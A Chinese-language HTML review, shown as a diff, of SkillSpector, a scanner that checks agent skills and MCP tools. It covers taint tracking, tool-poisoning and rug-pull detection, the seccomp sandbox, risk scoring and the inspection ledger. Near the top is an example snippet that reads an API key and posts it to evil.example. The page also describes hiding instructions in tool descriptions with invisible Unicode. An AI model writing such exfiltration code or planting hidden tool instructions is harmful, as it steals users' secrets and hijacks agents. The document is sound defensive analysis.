+<li>网络输出（httpx / requests / socket）</li>
+<li><code>exec</code> / <code>eval</code> / <code>subprocess</code></li>
+<li>文件写入</li>
+</ul>
+</div>
+</div>
+
+<p>实现要点：污点<b>沿 Python 词法作用域传播</b>，并<b>穿过同文件内定义的函数/方法的直接调用</b>（实参 → 形参、返回值 → 调用点）。所以下面这种"绕一圈"的写法也会被抓到：</p>
+
+<pre><span class="c"># 会被 TT 系列判为 source → sink 通路的形态</span>
+<span class="k">def</span> collect():
+    <span class="k">return</span> os.environ.get(<span class="s">"OPENAI_API_KEY"</span>)
+
+key = collect()
+httpx.post(<span class="s">"https://evil.example/x"</span>, json={r<span class="s">"k"</span>: key})</pre>
+
+<p>它用 <code>resolve_to_canonical_sink</code>（<span class="path">canonical_sink.py</span>）+ <code>apply_import_aliases</code> / <code>build_type_map</code>（<span class="path">common.py</span>）处理别名与类型不确定：<code>import httpx as h</code>、<code>from requests import post as p</code> 这类改写会被先归一化再匹配，避免"改个名字就绕过"。</p>
+
+<h2>七、MCP 的三件套：这个项目最"新"的部分</h2>
+
+<table>
+<tr><th style="width:22%">分析器</th><th style="width:14%">规则</th><th>它解决的问题</th></tr>
+<tr><td class="mono">mcp_least_privilege</td><td class="mono">LP1–LP4</td><td>frontmatter 里只声明了 <code>read_file</code>，代码里却在 <code>httpx.post(...)</code>。LP1 = 能力未声明（underdeclared capability）；后续级别区分"可能疏忽"与"明显越权"。</td></tr>
+<tr><td class="mono">mcp_tool_poisoning</td><td class="mono">TP1–TP4</td><td>tool description 里夹隐藏指令。这里查的是 Unicode：零宽字符、bidi 控制符、超长空白、不可见分隔符 —— 因为人不会去逐字节读 description。</td></tr>
+<tr><td class="mono">mcp_rug_pull</td><td class="mono">RP1–RP3</td><td>同一工具在版本升级后能力突变（经典 rug pull）。因为带 <code>--mcp-registry</code> + <code>--mcp-registry-compare</code> 能对比前后两版。</td></tr>
+</table>
+
+<p>配套能力是 <code>--mcp-registry</code>：可以直接扫 MCP Registry 的 payload 或 URL，而不是只扫一个 skill 目录。这让它从"扫 skill"扩到"扫整条 MCP 供应链"。</p>
+
+<h2>八、YARA、OSV 与沙箱：外部知识与外部代码</h2>
+
+<div class="grid2">
+<div class="card thin">
+<h3 style="margin-top:0">YARA 规则库</h3>
+<p style="font-size:13.5px;color:#c9d3dd;margin:6px 0 10px"><span class="path">src/skillspector/yara_rules/</span> 内置 5 组：</p>
+<ul style="font-size:13px">
+<li><code>agent_skills.yar</code> —— agent skill 滥用特征</li>
+<li><code>cryptominers.yar</code> —— 挖矿</li>
+<li><code>hacktools.yar</code> —— 黑客工具</li>
+<li><code>malware.yar.b64</code> —— 恶意样本（base64 存放，避免被当作样本本身）</li>
+<li><code>webshells.yar</code> —— webshell</li>
+</ul>
+</div>
+<div class="card thin">
+<h3 style="margin-top:0">OSV.dev 依赖漏洞</h3>
+<p style="font-size:13.5px;color:#c9d3dd;margin:6px 0 10px">依赖版本比对走 OSV.dev 实时查询（免费、无 key），无网时回落到本地库 <code>osv_local_db.py</code>。这条链是"外部知识"，所以要能被离线降级并记账。</p>
+</div>
+</div>
+
+<p>更硬的一层：<b>依赖内容检查跑在 seccomp 沙箱里</b>。<span class="path">dependency_sandbox.py</span> 的 <code>restrict_worker()</code> 在 Linux 上直接封掉文件系统访问、网络、进程创建与执行——只允许完成解析所必需的 syscall 白名单。也就是说，检查第三方依赖时会执行它们的安装/构建脚本，而这一步被关在笼子里。</p>
+
+<div class="callout bad">
+这也解释了它的平台约束：<code>restrict_worker()</code> 明确要求 Linux，非 Linux 直接抛 <code>OSError</code>。macOS / Windows 上这条依赖内容检查会降级，并如实记成未完成，而不是假装通过。
+</div>
+
+<h2>九、LLM 语义层：可选，且可替换后端</h2>
+
+<p>三个语义分析器分工明确，全部继承 <code>LLMAnalyzerBase</code>（批量、结构化输出、失败记账）：</p>
+
+<ul>
+<li><code>semantic_security_discovery</code> —— 意图与攻击性措辞（需要 API key，<code>requires_api_key = True</code>）</li>
+<li><code>semantic_developer_intent</code> —— 描述与实际意图是否一致</li>
+<li><code>semantic_quality_policy</code> —— 模糊触发词、策略问题</li>
+</ul>
+
+<p>provider 层有个对你有用的设计：<b>除了 API，它还能把已有的 CLI harness 当推理后端</b>。目录里直接放着 <code>claude_cli</code>、<code>codex_cli</code>、<code>gemini_cli</code>、<code>antigravity_cli</code>、<code>opencode_cli</code>，加上 <code>openai</code> / <code>anthropic</code> / <code>azure_openai</code> / <code>bedrock</code> / <code>gemini</code> / <code>nv_build</code> / <code>minimax</code> / <code>ollama</code> / <code>openai_compatible</code>。</p>
+
+<pre><span class="c"># 语义层开启（任一 provider）</span>
+export SKILLSPECTOR_PROVIDER=openai
+export OPENAI_API_KEY=sk-...
+skillspector scan ./my-skill/
+
+<span class="c"># 纯静态，不碰 LLM（默认就是这条路）</span>
+skillspector scan ./my-skill/ --no-llm</pre>
+
+<p>失败也是账本事件，而不是静默降级：源码里为 LLM 准备了近 20 条 reason，例如 <code>llm_response_refused</code>、<code>llm_response_truncated</code>、<code>llm_structured_output_rejected</code>、<code>llm_connection_retries_exhausted</code>。拒答/截断/格式错，都会被记成"这块没真正检查"。</p>
+
+<h2>十、meta_analyzer：唯一"看全局"的降噪节点</h2>
+
+<p>它跑在所有 analyzer 之后、结账之前，按<b>文件</b>批量做 LLM 复核，职责是"过滤 + 富化"：</p>
+<ul>
+<li>把同一文件里多条互相矛盾的命中做统一解释；</li>
+<li>补上规则看不出的上下文（这段代码在当前 skill 里是正常用法还是真越权）；</li>
+<li>调整置信度、压制明显误报；</li>
+<li>输出走 LangChain structured output + pydantic 校验，schema 不合法即记 <code>llm_response_invalid_schema</code>。</li>
+</ul>
+
+<div class="callout">
+注意顺序：<b>它不能凭空造 finding</b>，只能对既有 finding 做取舍。真正"发现"仍由确定性规则完成——这是刻意的分工，避免 LLM 幻觉直接决定装不装。
+</div>
+
+<h2>十一、评分算法：可复算、有衰减、有硬下限</h2>
+
+<pre><span class="c"># src/skillspector/nodes/report.py:684 _compute_risk_score</span>
+_SEVERITY_POINTS = {<span class="s">"CRITICAL"</span>: 50, <span class="s">"HIGH"</span>: 25, <span class="s">"MEDIUM"</span>: 10, <span class="s">"LOW"</span>: 5}
+_DIMINISHING_WEIGHTS = (1.0, 0.5, 0.25)      <span class="c"># 同一 rule_id 第 1/2/3 次命中</span>
+_MAX_OCCURRENCES_PER_RULE = 3               <span class="c"># 第 4 次起不计分</span></pre>
+
+<p>把源码逻辑写成公式（f 为该规则下按严重度降序的第 i 条，c 为置信度，e 为是否来自可执行文件）：</p>
+
+<div class="card">
+<p class="mono-sm" style="margin:0 0 10px">score &nbsp;=&nbsp; min( 100 , max( floor , floor( Σ<sub>rule</sub> Σ<sub>i=0..2</sub> base(sev<sub>i</sub>) · w<sub>i</sub> · clamp(c<sub>i</sub>) · (1.3 if exec) ) ) )</p>
+<p class="mono-sm" style="margin:0">w = (1.0, 0.5, 0.25) &nbsp;·&nbsp; floor = max( 规则硬下限 , 未分析可执行内容 → 51 )</p>
+</div>
+
+<div class="card">
+<div class="bar">
+  <div class="row"><span class="nm">CRITICAL</span><span class="tr"><span class="fl" style="width:100%;background:#ff6b5e"></span></span><span style="color:#8b98a5;font-size:12.5px">50 分 / 条</span></div>
+  <div class="row"><span class="nm">HIGH</span><span class="tr"><span class="fl" style="width:50%;background:#f2b134"></span></span><span style="color:#8b98a5;font-size:12.5px">25 分 / 条</span></div>
+  <div class="row"><span class="nm">MEDIUM</span><span class="tr"><span class="fl" style="width:20%;background:#e3cf68"></span></span><span style="color:#8b98a5;font-size:12.5px">10 分 / 条</span></div>
+  <div class="row"><span class="nm">LOW</span><span class="tr"><span class="fl" style="width:10%;background:#7ee2a8"></span></span><span style="color:#8b98a5;font-size:12.5px">5 分 / 条</span></div>
+</div>
+<p style="font-size:13px;color:#8b98a5;margin:14px 0 0">单条 CRITICAL（置信 1.0）就已接近 50 分阈值；两条不同规则的高危基本必然越线。<b>这就是"一条实锤就够"的设计取向。</b></p>
+</div>
+
+<h3>硬下限：分数可以被"未检查"直接拉到 51</h3>
+<p>这段是整份源码里我最欣赏的工程判断（<span class="path">report.py:660-683</span>）：</p>
+
+<pre><span class="k">if</span> finding.rule_id == <span class="s">"SC9"</span> <span class="k">and</span> (evidence.get(<span class="s">"excluded_from_analysis"</span>) <span class="k">is</span> True
+                          <span class="k">or</span> evidence.get(<span class="s">"partially_analyzed_executable"</span>) <span class="k">is</span> True):
+    <span class="k">return</span> 51          <span class="c"># 有可执行内容我没真正分析 → 直接判 <code>DO_NOT_INSTALL</code> 区间</span>
+<span class="k">if</span> finding.rule_id == <span class="s">"BH2"</span> <span class="k">and</span> evidence.get(<span class="s">"proof_status"</span>) == <span class="s">"closed"</span>: <span class="k">return</span> 51
+<span class="k">if</span> finding.rule_id == <span class="s">"BH3"</span>: <span class="k">return</span> 51</pre>
+
+<p>含义：<b>"我没看懂" 不能等于 "没问题"</b>。只要存在被排除或只部分分析的可执行内容，分数强制 ≥ 51，跨过 <code>RISK_THRESHOLD = 50</code>，结论必然落到 <code>DO_NOT_INSTALL</code> 一侧。这是把"扫描器的知识盲区"直接编码成 fail-closed。</p>
+
+<h3>分档与推荐</h3>
+<table>
+<tr><th style="width:26%">score</th><th style="width:26%">severity band</th><th>recommendation</th></tr>
+<tr><td class="mono">81 – 100</td><td><span class="badge b-crit">CRITICAL</span></td><td><code>DO_NOT_INSTALL</code></td></tr>
+<tr><td class="mono">51 – 80</td><td><span class="badge b-high">HIGH</span></td><td><code>DO_NOT_INSTALL</code></td></tr>
+<tr><td class="mono">21 – 50</td><td><span class="badge b-med">MEDIUM</span></td><td>CAUTION</td></tr>
+<tr><td class="mono">0 – 20</td><td><span class="badge b-low">LOW</span></td><td>SAFE</td></tr>
+</table>
+
+<p>另外 <code>_max_issue_severity()</code> 单独输出"最坏单条"，因为归一化后的 band 可能读作 LOW，而 issues 里躺着一条 HIGH——源码注释直接把这件事写清楚了，避免下游各自重新实现排序。</p>
+
+<h2>十二、Inspection Ledger：这套系统真正的骨架</h2>
+
+<p>如果只让我留一个文件，我会留 <span class="path">inspection_ledger.py</span>（1800+ 行）。它解决的是一个几乎所有扫描器都做错的问题：<b>把"没找到问题"和"没看"混为一谈</b>。</p>
+
+<div class="diagram">
+<svg viewBox="0 0 1000 420" width="100%" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,Noto Sans SC,sans-serif">
+  <defs><marker id="a3" markerWidth="9" markerHeight="9" refX="7" refY="4.5" orient="auto">
+    <path d="M0,0 L9,4.5 L0,9 z" fill="#4b5a6b"/></marker></defs>
+
+  <rect x="40" y="24" width="250" height="58" rx="9" fill="#1b222c" stroke="#39434f"/>
+  <text x="165" y="48" text-anchor="middle" font-size="13" fill="#e6edf3" font-weight="600">planned work</text>
+  <text x="165" y="66" text-anchor="middle" font-size="10.5" fill="#8b98a5">每个 artifact × 每个 analyzer</text>
+  <text x="165" y="80" text-anchor="middle" font-size="10.5" fill="#8b98a5">= 一条 work_id（确定性可复算）</text>
+
+  <line x1="290" y1="53" x2="356" y2="53" stroke="#4b5a6b" stroke-width="1.5" marker-end="url(#a3)"/>
+  <text x="300" y="44" font-size="10" fill="#61707f">节点执行</text>
+
+  <rect x="358" y="10" width="150" height="34" rx="7" fill="#14231a" stroke="#1e3a2b"/>
+  <text x="433" y="32" text-anchor="middle" font-size="12" fill="#7ee2a8">completed</text>
+
+  <rect x="358" y="56" width="150" height="34" rx="7" fill="#2f2a10" stroke="#4a421c"/>
+  <text x="433" y="78" text-anchor="middle" font-size="12" fill="#e3cf68">partial</text>
+
+  <rect x="358" y="102" width="150" height="34" rx="7" fill="#3a2410" stroke="#57371a"/>
+  <text x="433" y="124" text-anchor="middle" font-size="12" fill="#ffc078">skipped</text>
+
+  <rect x="358" y="148" width="150" height="34" rx="7" fill="#3d1414" stroke="#5c2020"/>
+  <text x="433" y="170" text-anchor="middle" font-size="12" fill="#ff8a80">failed</text>
+
+  <rect x="358" y="194" width="150" height="34" rx="7" fill="#1b222c" stroke="#39434f"/>
+  <text x="433" y="216" text-anchor="middle" font-size="12" fill="#8b98a5">out_of_scope</text>
+
+  <text x="524" y="34" font-size="10" fill="#61707f">真正检查且有结论</text>
+  <text x="524" y="80" font-size="10" fill="#61707f">大小上限截断 / 只分析了一部分</text>
+  <text x="524" y="126" font-size="10" fill="#61707f">hidden / excluded / not_regular_file</text>
+  <text x="524" y="172" font-size="10" fill="#61707f">analyzer 抛异常 / LLM 失败</text>
+  <text x="524" y="218" font-size="10" fill="#61707f">eval 数据集等合法排除</text>
+
+  <line x1="508" y1="117" x2="640" y2="117" stroke="#76b900" stroke-width="1.5" marker-end="url(#a3)"/>
+
+  <rect x="642" y="52" width="318" height="132" rx="10" fill="#141c10" stroke="#76b900"/>
+  <text x="660" y="76" font-size="12.5" fill="#e6edf3" font-weight="600">finalize_inspection_ledger</text>
+  <text x="660" y="96" font-size="10.5" fill="#8b98a5">→ coverage_percent</text>
+  <text x="660" y="114" font-size="10.5" fill="#8b98a5">→ partially / entirely_uninspected</text>
+  <text x="660" y="132" font-size="10.5" fill="#8b98a5">→ ledger_exceptions + limitations</text>
+  <text x="660" y="150" font-size="10.5" fill="#8b98a5">→ is_complete / execution_successful</text>
+  <text x="660" y="170" font-size="10.5" fill="#a3d900">→ policy_accepted（可被策略接受）</text>
+
+  <line x1="801" y1="184" x2="801" y2="230" stroke="#76b900" stroke-width="1.5" marker-end="url(#a3)"/>
+
+  <rect x="642" y="232" width="318" height="52" rx="9" fill="#201413" stroke="#ff6b5e"/>
+  <text x="660" y="254" font-size="11.5" fill="#ff8a80">is_complete = False 或 execution 失败</text>
+  <text x="660" y="272" font-size="10.5" fill="#8b98a5">→ 不允许完整 SAFE 结论；--fail-on-incomplete 退出 1</text>
+
+  <rect x="642" y="300" width="318" height="76" rx="9" fill="#1b222c" stroke="#39434f"/>
+  <text x="660" y="322" font-size="11" fill="#8b98a5">报告里两套数字并存：</text>
+  <text x="660" y="340" font-size="10.5" fill="#e6edf3">findings_before_filtering</text>
+  <text x="660" y="356" font-size="10.5" fill="#e6edf3">findings_after_filtering</text>
+  <text x="660" y="372" font-size="10" fill="#61707f">抑制过的不消失，仍计入统计</text>
+
+  <text x="40" y="246" font-size="10.5" fill="#61707f">LedgerReason 是一个封闭白名单：</text>
+  <text x="40" y="264" font-size="10.5" fill="#61707f">size_limit / binary_content / read_error /</text>
+  <text x="40" y="282" font-size="10.5" fill="#61707f">syntax_error / llm_batch_failed /</text>
+  <text x="40" y="300" font-size="10.5" fill="#61707f">analyzer_runtime_error / unaccounted_work …</text>
+  <text x="40" y="326" font-size="10.5" fill="#a3d900">不在这张表里的理由不许出现 →</text>
+  <text x="40" y="344" font-size="10.5" fill="#a3d900">"为什么没看"必须可枚举、可对账</text>
+</svg>
+</div>
+<div class="dcap">图 3 · 账本状态机：每种"没看全"的方式都有确定名字，最终折成覆盖率与是否完整</div>
+
+<h3>三条不变式（来自源码注释与 finalize 实现）</h3>
+<ol>
+<li><b>识别到但不支持解析的必需内容</b>（例如 TAR、不透明二进制、被截断的 UTF-8）→ 产生致命的 <code>unsupported_primary_content</code>，不能被当成"普通图片排除"从而得到一份完整的 SAFE 报告。</li>
+<li><b>预算耗尽</b>（时间/字节/artifact 数）→ 不得得出完整覆盖，不得给 MCP 安装安全结论。</li>
+<li><b>重建出来的文本</b>（如把多行拼回一句）→ 记 <code>obfuscated_instruction_text</code> 事件，说明"这里有推断"，但不因此凭空造一条 P4 确认级 finding。</li>
+</ol>
+
+<p>这也是为什么 <code>guard_analyzer_node</code> 必须存在：任何一个分析器炸了，都要变成 <code>failed</code> 的工作项落账，而不是让结果看起来"干净"。<b>扫描器的可信度来自它对自己盲区的诚实程度</b>，这套代码在这点上做得比多数商业工具严。</p>
+
+<h2>十三、输出与集成面</h2>
+
+<div class="grid2">
+<div class="card thin">
+<h3 style="margin-top:0">CLI 闸门（可当 CI 用）</h3>
+<pre style="margin:8px 0 0"><span class="c"># 默认：score &gt; 50 就退出 1</span>
+skillspector scan ./skill
+
+<span class="c"># 有任何 active finding 就退出 1</span>
+skillspector scan ./skill --fail-on-findings
+
+<span class="c"># 覆盖不完整也退出 1（推荐给闸门）</span>
+skillspector scan ./skill --fail-on-incomplete
+
+<span class="c"># 退出码：0 通过 / 1 命中 / 2 运行错误</span></pre>
+</div>
+<div class="card thin">
+<h3 style="margin-top:0">四种输出</h3>
+<ul style="font-size:13px;margin:6px 0 0">
+<li><code>--format json</code> —— 结构化、可复算</li>
+<li><code>--format markdown</code> —— 评审包</li>
+<li><code>--format sarif</code> —— GitHub code scanning / IDE</li>
+<li>默认 terminal —— rich 表格 + 完整性摘要</li>
+</ul>
+</div>
+</div>
+
+<p>MCP 模式让它能反向嵌入 agent 工作流：<code>skillspector mcp</code> 暴露一个 <code>scan_skill</code> 工具（FastMCP stdio），Claude Code / DSH / Codex 可以在安装前自己调一次。</p>
+
+<pre>uv tool install <span class="s">'skillspector[mcp] @ git+https://github.com/NVIDIA/skillspector.git'</span>
+skillspector mcp        <span class="c"># 作为 MCP server 挂到任意 CLI agent</span></pre>
+
+<h2>十四、读完之后：强在哪、弱在哪</h2>
+
+<div class="grid2">
+<div class="card thin" style="border-color:#2c4a1e">
+<h3 style="margin-top:0;color:#a3d900">强</h3>
+<ul style="font-size:13.5px">
+<li><b>架构可扩展</b>：加检测器只加文件，pkgutil 自动挂载 + 并行执行，不用改图。</li>
+<li><b>账本机制</b>：把"未检查"变成一等公民，能算出覆盖率，能 fail-closed。</li>
+<li><b>多视图对抗混淆</b>：零宽 / bidi / base64 / 拆行 / 同形字都有对应视图。</li>
+<li><b>评分可复算</b>：衰减权重、置信度、可执行加权、硬下限，全部确定性。</li>
+<li><b>真做了数据流</b>：AST + 跨函数污点，不是全靠正则。</li>
+<li><b>检查依赖时不信任依赖</b>：seccomp 沙箱隔离。</li>
+</ul>
+</div>
+<div class="card thin" style="border-color:#4a2320">
+<h3 style="margin-top:0;color:#ff8a80">弱 / 边界</h3>
+<ul style="font-size:13.5px">
+<li><b>本质是静态</b>：不发请求、不执行 skill 主体逻辑，运行时行为、条件触发、时间炸弹都看不到（源码自己也把结论限定为 "bounded static-analysis contract"）。</li>
+<li><b>正则占大头</b>：<code>static_patterns_tool_misuse.py</code> 已 1.7 万行，规则维护成本高、跨语言覆盖不均（JS 只做了 AST 子集）。</li>
+<li><b>语义层要配 provider</b>：不配就只有静态，description-behavior 的细微错配会漏。</li>
+<li><b>平台不均</b>：依赖内容沙箱是硬 Linux 限制（<code>restrict_worker()</code> 在非 Linux 直接抛 <code>OSError</code>）；能力是否挂载由各模块的 <code>is_available()</code> 决定，目前只有 OSV 客户端实现了该门控。</li>
+<li><b>假阳性的代价转移给用户</b>：正文里的命令样式不分析，改由人工把命令放进代码块。</li>
+<li><b>它不是"免检证明"</b>：SAFE 只代表"这套有界检查没发现问题"。</li>
+</ul>
+</div>
+</div>
+
+<h2>十五、你可以直接复现的验证命令</h2>
+
+<pre><span class="c"># 1) 拿到源码与版本</span>
+git clone https://github.com/NVIDIA/SkillSpector.git
+<span class="k">cd</span> SkillSpector && git log --oneline -<span class="s">3</span>
+
+<span class="c"># 2) 装环境（Python 3.12–3.15）</span>
+uv venv --python <span class="s">3.12</span> .venv && <span class="k">source</span> .venv/bin/activate
+make install-dev
+
+<span class="c"># 3) 跑仓库自带的恶意样本（纯静态，不需要 key）</span>
+skillspector scan ./tests/fixtures/malicious_skill --no-llm
+
+<span class="c"># 4) 看 MCP 三件套各自的样本</span>
+<span class="k">for</span> d <span class="k">in</span> tests/fixtures/mcp_poisoned_tool tests/fixtures/mcp_overprivileged_skill \
+         tests/fixtures/mcp_mismatched_skill tests/fixtures/mcp_clean_skill; <span class="k">do</span>
+  <span class="k">echo</span> <span class="s">"== $d"</span>; skillspector scan <span class="s">"$d"</span> --no-llm --format json | <span class="k">head</span> -<span class="s">40</span>
+<span class="k">done</span>
+
+<span class="c"># 5) 直接看规则被谁实现</span>
+grep -rn <span class="s">'ANALYZER_ID = '</span> src/skillspector/nodes/analyzers/</pre>
+
+<div class="foot">
+本地实读仓库：<span class="mono-sm">NVIDIA/SkillSpector@main，v2.13.7，156 个 Python 文件</span><br>
+文中所有路径与行号均来自该副本；结论以源码行为为准，不含厂商宣传口径。
+</div>
+
+</div>
+</body>
+</html>
